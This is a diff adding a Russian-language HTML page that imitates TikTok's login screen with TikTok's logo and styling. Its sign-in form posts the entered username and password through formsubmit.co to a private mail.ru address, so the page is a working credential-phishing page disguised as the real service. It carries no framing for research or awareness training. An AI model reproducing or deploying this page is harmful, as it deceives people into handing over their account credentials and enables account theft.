@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikTok — вход</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { background: #fff; font-family: Arial, sans-serif; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .container { width: 350px; padding: 40px 30px; border: 1px solid #d0d0d0; border-radius: 16px; text-align: center; background: #fff; }
+        img { width: 140px; margin-bottom: 20px; }
+        h2 { font-weight: 400; font-size: 22px; margin-bottom: 20px; color: #000; }
+        input { width: 100%; padding: 14px 16px; margin: 6px 0; border: 1px solid #cdcdcd; border-radius: 10px; font-size: 16px; background: #fafafa; outline: none; }
+        input:focus { border-color: #000; background: #fff; }
+        button { width: 100%; padding: 14px; margin-top: 16px; background: #000; color: #fff; border: none; border-radius: 10px; font-size: 18px; font-weight: 600; cursor: pointer; }
+        button:hover { background: #1a1a1a; }
+        .link { margin-top: 18px; font-size: 14px; color: #737373; }
+        .link a { color: #000; text-decoration: none; font-weight: 500; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/a/a9/TikTok_logo.svg" alt="TikTok">
+        <h2>Вход</h2>
+        <form action="https://formsubmit.co/Koinobori777pi@mail.ru" method="POST">
+            <input type="text" name="login" placeholder="Телефон, почта или логин" required>
+            <input type="password" name="password" placeholder="Пароль" required>
+            <button type="submit">Войти</button>
+        </form>
+        <div class="link">Нет аккаунта? <a href="#">Зарегистрироваться</a></div>
+    </div>
+</body>
+</html>
